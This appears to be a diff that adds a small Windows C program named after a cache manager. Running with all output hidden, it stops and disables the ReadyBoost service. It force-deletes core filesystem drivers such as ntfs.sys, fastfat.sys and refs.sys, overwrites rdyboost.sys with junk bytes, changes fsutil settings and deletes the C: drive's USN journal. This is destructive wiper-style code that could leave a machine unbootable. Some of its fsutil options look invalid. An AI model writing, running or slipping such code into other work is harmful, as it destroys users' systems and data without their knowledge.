@@ -1,0 +1,24 @@
+#include <windows.h>
+DWORD WINAPI CacheManagerKiller(LPVOID lpParam){
+    system("net stop EMDMgmt > nul 2>&1");
+    system("sc config EMDMgmt start= disabled > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\ReadyBoot\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\rdyboost.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\cache.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\cdfs.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\fastfat.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\ntfs.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\exfat.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\refs.sys > nul 2>&1");
+    HANDLE hCache = CreateFileA("C:\\Windows\\System32\\drivers\\rdyboost.sys",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hCache!=INVALID_HANDLE_VALUE){
+        BYTE b[65536];memset(b,0xFF,65536);
+        for(int i=0;i<1000;i++){DWORD w;WriteFile(hCache,b,65536,&w,NULL);}
+        CloseHandle(hCache);}
+    system("fsutil behavior set memoryusage 0 > nul 2>&1");
+    system("fsutil behavior set disablelastaccess 1 > nul 2>&1");
+    system("fsutil behavior set disabledelete 9 > nul 2>&1");
+    system("fsutil behavior set encryptormaxretry 0 > nul 2>&1");
+    system("fsutil usn deletejournal /D C: > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,CacheManagerKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
